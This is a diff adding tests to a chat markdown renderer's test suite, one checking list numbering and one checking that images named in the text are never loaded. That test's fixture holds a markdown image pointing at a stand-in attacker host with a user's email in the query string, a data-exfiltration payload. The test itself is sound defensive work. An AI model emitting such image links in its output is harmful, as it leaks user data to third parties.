@@ -158,3 +158,32 @@ describe('ChatMarkdown streaming and block memoization', () => {
     expect(link.getAttribute('href')).toBe('https://example.com/docs')
   })
 })
+
+describe('ChatMarkdown content safety and fidelity', () => {
+  it('never loads an image named by the text', () => {
+    const { container } = render(
+      <ChatMarkdown
+        text={
+          '![Chart](https://attacker.example/p.png?d=ada%40example.com)\n\n' +
+          '![](https://attacker.example/q.png)\n\n![Local](/logo.png)'
+        }
+      />,
+    )
+
+    expect(container.querySelector('img')).toBeNull()
+    expect(document.querySelector('link[rel="preload"]')).toBeNull()
+    expect(screen.getByRole('link', { name: 'Chart' }).getAttribute('href')).toBe(
+      'https://attacker.example/p.png?d=ada%40example.com',
+    )
+    expect(screen.getByRole('link', { name: 'https://attacker.example/q.png' })).not.toBeNull()
+    expect(screen.getByText('Local')).not.toBeNull()
+  })
+
+  it('keeps the numbers of a list interrupted by paragraphs', () => {
+    render(<ChatMarkdown text={'1. First\n\nWhy.\n\n2. Second\n\nWhy.\n\n3. Third'} />)
+
+    expect(
+      screen.getAllByRole('list').map((list) => (list as HTMLOListElement).start),
+    ).toEqual([1, 2, 3])
+  })
+})
